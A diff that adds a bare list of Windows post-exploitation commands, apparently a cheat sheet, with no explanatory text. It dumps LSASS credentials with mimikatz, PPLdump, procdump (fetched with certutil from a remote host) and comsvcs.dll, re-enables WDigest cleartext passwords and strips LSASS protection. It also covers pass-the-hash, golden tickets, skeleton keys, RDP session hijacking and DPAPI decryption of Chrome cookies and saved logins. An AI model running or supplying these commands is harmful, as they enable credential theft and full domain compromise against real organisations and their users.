@@ -1,0 +1,62 @@
+PS C:\temp\mimikatz> .\mimikatz "privilege::debug" "sekurlsa::logonpasswords" exit
+PS C:\temp\mimikatz> .\mimikatz
+mimikatz # privilege::debug
+mimikatz # log
+mimikatz # sekurlsa::logonpasswords
+mimikatz # sekurlsa::wdigest
+mimikatz_command -f sekurlsa::logonPasswords full
+mimikatz_command -f sekurlsa::wdigest
+reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /f /d 1
+reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa
+mimikatz # !+
+mimikatz # !processprotect /process:lsass.exe /remove
+mimikatz # token::elevate
+mimikatz # !processprotect /process:lsass.exe
+mimikatz # !-
+PPLdump.exe [-v] [-d] [-f] <PROC_NAME|PROC_ID> <DUMP_FILE>
+PPLdump.exe lsass.exe lsass.dmp
+PPLdump.exe -v 720 out.dmp
+tasklist |findstr lsaiso
+mimikatz # misc::memssp
+certutil -urlcache -split -f http://live.sysinternals.com/procdump.exe C:\Users\Public\procdump.exe
+C:\Users\Public\procdump.exe -accepteula -ma lsass.exe lsass.dmp
+net use Z: https://live.sysinternals.com
+tasklist /fi "imagename eq lsass.exe" # Find lsass's pid
+Z:\procdump.exe -accepteula -ma $lsass_pid lsass.dmp
+rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $lsass_pid C:\temp\lsass.dmp full
+mimikatz # sekurlsa::minidump lsass.dmp
+mimikatz # sekurlsa::logonPasswords
+mimikatz # sekurlsa::pth /user:SCCM$ /domain:IDENTITY /ntlm:e722dfcd077a2b0bbe154a1b42872f4e /run:powershell
+.\mimikatz kerberos::golden /admin:ADMINACCOUNTNAME /domain:DOMAINFQDN /id:ACCOUNTRID /sid:DOMAINSID /krbtgt:KRBTGTPASSWORDHASH /ptt
+.\mimikatz "kerberos::golden /admin:DarthVader /domain:rd.lab.adsecurity.org /id:9999 /sid:S-1-5-21-135380161-102191138-581311202 /krbtgt:13026055d01f235d67634e109da03321 /startoffset:0 /endin:600 /renewmax:10080 /ptt" exit
+misc::skeleton
+net use p: \\WIN-PTELU2U07KG\admin$ /user:john mimikatz
+rdesktop 10.0.0.2:3389 -u test -p mimikatz -d pentestlab
+ts::sessions
+ts::remote /id:2
+query user
+create sesshijack binpath= "cmd.exe /k tscon 1 /dest:rdp-tcp#55"
+net start sesshijack
+sc queryex termservice
+tasklist /M:rdpcorets.dll
+netstat -nob | Select-String TermService -Context 1
+procdump64.exe -ma 988 -accepteula C:\svchost.dmp
+strings -el svchost* | grep Password123 -C3
+ts::logonpasswords
+dir C:\Users\<username>\AppData\Local\Microsoft\Credentials\*
+$ mimikatz dpapi::cred /in:C:\Users\<username>\AppData\Local\Microsoft\Credentials\2647629F5AA74CD934ECD2F88D64ECD0
+$ mimikatz !sekurlsa::dpapi
+$ mimikatz dpapi::cred /in:C:\Users\<username>\AppData\Local\Microsoft\Credentials\2647629F5AA74CD934ECD2F88D64ECD0 /masterkey:95664450d90eb2ce9a8b1933f823b90510b61374180ed5063043273940f50e728fe7871169c87a0bba5e0c470d91d21016311727bce2eff9c97445d444b6a17b
+dpapi::chrome /in:"%localappdata%\Google\Chrome\User Data\Default\Cookies" /unprotect
+dpapi::chrome /in:"C:\Users\kbell\AppData\Local\Google\Chrome\User Data\Default\Cookies" /masterkey:9a6f199e3d2e698ce78fdeeefadc85c527c43b4e3c5518c54e95718842829b12912567ca0713c4bd0cf74743c81c1d32bbf10020c9d72d58c99e731814e4155b
+dpapi::chrome /in:"%localappdata%\Google\Chrome\User Data\Default\Login Data" /unprotect
+mimikatz(commandline) # vault::cred /patch
+TargetName : Domain:batch=TaskScheduler:Task:{CF3ABC3E-4B17-ABCD-0003-A1BA192CDD0B} / <NULL>
+UserName   : DOMAIN\user
+Comment    : <NULL>
+Type       : 2 - domain_password
+Persist    : 2 - local_machine
+Flags      : 00004004
+Credential : XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
+Attributes : 0
+vault::cred /in:C:\Users\demo\AppData\Local\Microsoft\Vault\"
